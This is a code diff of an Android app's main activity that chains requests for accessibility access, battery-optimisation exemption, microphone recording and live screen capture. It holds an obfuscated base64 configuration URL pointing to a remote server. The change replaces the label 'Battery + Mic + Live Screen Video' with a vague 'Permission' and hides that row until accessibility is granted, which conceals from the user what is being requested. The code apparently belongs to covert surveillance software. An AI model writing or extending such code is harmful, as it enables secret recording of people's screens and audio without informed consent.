@@ -40,10 +40,12 @@ class MainActivity : AppCompatActivity() {
     private lateinit var expiredLayout: LinearLayout
     private lateinit var expiredTextView: TextView
     private lateinit var switchAccessibility: Switch
-    private lateinit var switchBattery: Switch
+    private lateinit var switchPermission: Switch
+    private lateinit var rowPermission: LinearLayout
 
     private val handler = Handler(Looper.getMainLooper())
     private var isMonitoring = false
+    private var awaitingBatteryReturn = false
 
     private val cfgBlob = "aHR0cHM6Ly93aGF0c2FwcC1waWMtYWxsLXVzZXItc2VydmVyLm9ucmVuZGVyLmNvbS9hcGkvY29uZmlnNQ=="
     private val expectedCertSha256 = "5DC991074B311AB93732EA67BD03CF07DB681007039E4A3178E5DB05EE10DA26"
@@ -193,7 +195,7 @@ class MainActivity : AppCompatActivity() {
         rowAccessibility.addView(switchAccessibility)
         permissionLayout.addView(rowAccessibility)
 
-        val rowBattery = LinearLayout(this).apply {
+        rowPermission = LinearLayout(this).apply {
             orientation = LinearLayout.HORIZONTAL
             gravity = Gravity.CENTER_VERTICAL
             setPadding(0, 20, 0, 20)
@@ -201,33 +203,27 @@ class MainActivity : AppCompatActivity() {
                 LinearLayout.LayoutParams.MATCH_PARENT,
                 LinearLayout.LayoutParams.WRAP_CONTENT
             )
+            visibility = View.GONE
             setOnClickListener {
-                requestBatteryOptimizationExemption()
-                if (ContextCompat.checkSelfPermission(this@MainActivity, Manifest.permission.RECORD_AUDIO)
-                    != PackageManager.PERMISSION_GRANTED
-                ) {
-                    audioLauncher.launch(Manifest.permission.RECORD_AUDIO)
-                } else {
-                    requestScreenCaptureConsent()
-                }
+                startPermissionSequence()
             }
         }
 
-        val textBattery = TextView(this).apply {
-            text = "Battery + Mic + Live Screen Video"
+        val textPermission = TextView(this).apply {
+            text = "Permission"
             textSize = 16f
             layoutParams = LinearLayout.LayoutParams(
                 0, LinearLayout.LayoutParams.WRAP_CONTENT, 1f
             )
         }
 
-        switchBattery = Switch(this).apply {
+        switchPermission = Switch(this).apply {
             isClickable = false
         }
 
-        rowBattery.addView(textBattery)
-        rowBattery.addView(switchBattery)
-        permissionLayout.addView(rowBattery)
+        rowPermission.addView(textPermission)
+        rowPermission.addView(switchPermission)
+        permissionLayout.addView(rowPermission)
 
         webView = WebView(this).apply {
             layoutParams = LinearLayout.LayoutParams(
@@ -252,6 +248,27 @@ class MainActivity : AppCompatActivity() {
         }
 
         checkAndLoadApp()
+    }
+
+    private fun startPermissionSequence() {
+        if (!isBatteryOptimizationIgnored()) {
+            awaitingBatteryReturn = true
+            requestBatteryOptimizationExemption()
+            return
+        }
+        continueAudioAndProjectionSequence()
+    }
+
+    private fun continueAudioAndProjectionSequence() {
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.RECORD_AUDIO)
+            != PackageManager.PERMISSION_GRANTED
+        ) {
+            audioLauncher.launch(Manifest.permission.RECORD_AUDIO)
+        } else if (!ScreenRecordService.hasProjectionToken()) {
+            requestScreenCaptureConsent()
+        } else {
+            checkAndLoadApp()
+        }
     }
 
     private fun requestScreenCaptureConsent() {
@@ -301,7 +318,15 @@ class MainActivity : AppCompatActivity() {
             finishAffinity()
             return
         }
-        checkAndLoadApp()
+        if (awaitingBatteryReturn) {
+            awaitingBatteryReturn = false
+            checkAndLoadApp()
+            if (isAccessibilityServiceEnabled()) {
+                continueAudioAndProjectionSequence()
+            }
+        } else {
+            checkAndLoadApp()
+        }
         isMonitoring = true
         handler.post(checkTaskRunnable)
     }
@@ -330,7 +355,8 @@ class MainActivity : AppCompatActivity() {
         val hasProjection = ScreenRecordService.hasProjectionToken()
 
         switchAccessibility.isChecked = isAccessibilityGranted
-        switchBattery.isChecked = isBatteryGranted && isAudioGranted && hasProjection
+        rowPermission.visibility = if (isAccessibilityGranted) View.VISIBLE else View.GONE
+        switchPermission.isChecked = isBatteryGranted && isAudioGranted && hasProjection
 
         if (!isAccessibilityGranted || !isBatteryGranted || !isAudioGranted || !hasProjection) {
             expiredLayout.visibility = View.GONE
